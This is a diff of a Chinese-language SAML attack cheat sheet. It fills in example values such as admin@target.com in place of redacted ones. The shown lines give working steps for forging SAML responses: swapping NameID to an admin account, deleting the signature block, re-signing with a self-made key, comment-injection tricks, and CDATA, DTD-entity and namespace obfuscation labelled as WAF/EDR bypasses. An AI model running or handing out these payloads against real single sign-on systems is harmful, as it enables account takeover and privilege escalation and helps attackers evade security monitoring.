@@ -24,8 +24,8 @@ _SAML Raider工具_
 echo "SAML_RESPONSE_BASE64" | base64 -d > saml.xml
 
 # 3. 修改断言中的NameID(提权为admin):
-# 原始: <NameID><EMAIL-REDACTED></NameID>
-# 修改: <NameID><EMAIL-REDACTED></NameID>
+# 原始: <NameID>user@target.com</NameID>
+# 修改: <NameID>admin@target.com</NameID>
 
 # 4. 删除签名块(删除整个<Signature>...</Signature>):
 xmlstarlet ed -d "//*[local-name()='Signature']" saml.xml > saml_modified.xml
@@ -78,12 +78,12 @@ _SAML Response篡改身份信息和重放攻击_
 echo "BASE64_SAML_RESPONSE" | base64 -d > saml_resp.xml
 
 # 3. 修改关键字段:
-# - NameID: 修改为目标用户 (<EMAIL-REDACTED>)
+# - NameID: 修改为目标用户 (admin@target.com)
 # - Audience: 确保匹配SP
 # - Conditions/NotBefore/NotOnOrAfter: 确保时间有效
 
 # 使用xmlstarlet修改:
-xmlstarlet ed -N saml="urn:oasis:names:tc:SAML:2.0:assertion"   -u "//saml:NameID" -v "<EMAIL-REDACTED>" saml_resp.xml > modified.xml
+xmlstarlet ed -N saml="urn:oasis:names:tc:SAML:2.0:assertion"   -u "//saml:NameID" -v "admin@target.com" saml_resp.xml > modified.xml
 
 # 4. 重新编码提交:
 cat modified.xml | base64 -w0 > encoded.txt
@@ -119,8 +119,8 @@ openssl req -new -x509 -days 365 -nodes -newkey rsa:2048   -keyout my.key -out m
 xmlsec1 --sign --privkey-pem my.key --id-attr:ID Assertion saml_resp.xml
 
 # 4. Comment注入绕过:
-# admin<!-- -->@target.com 可能被解析为 <EMAIL-REDACTED>
-# 在NameID中注入: <EMAIL-REDACTED><!---->.evil.com
+# admin<!-- -->@target.com 可能被解析为 admin@target.com
+# 在NameID中注入: admin@target.com<!---->.evil.com
 ```
 
 **WAF/EDR 绕过变体：**
@@ -130,15 +130,15 @@ _XML编码混淆和多种格式变体绕过WAF对SAML的检测_
 ```
 # 1. XML编码混淆:
 # 使用CDATA段包裹payload:
-<NameID><![CDATA[<EMAIL-REDACTED>]]></NameID>
+<NameID><![CDATA[admin@target.com]]></NameID>
 
 # 2. DTD定义实体:
-<!DOCTYPE foo [<!ENTITY user "<EMAIL-REDACTED>">]>
+<!DOCTYPE foo [<!ENTITY user "admin@target.com">]>
 <NameID>&user;</NameID>
 
 # 3. XML命名空间混淆:
 <saml:NameID xmlns:saml="urn:oasis:names:tc:SAML:2.0:assertion"
-             xmlns:x="http://evil.com"><EMAIL-REDACTED></saml:NameID>
+             xmlns:x="http://evil.com">admin@target.com</saml:NameID>
 
 # 4. 编码SAMLResponse的不同方式:
 # 标准Base64:
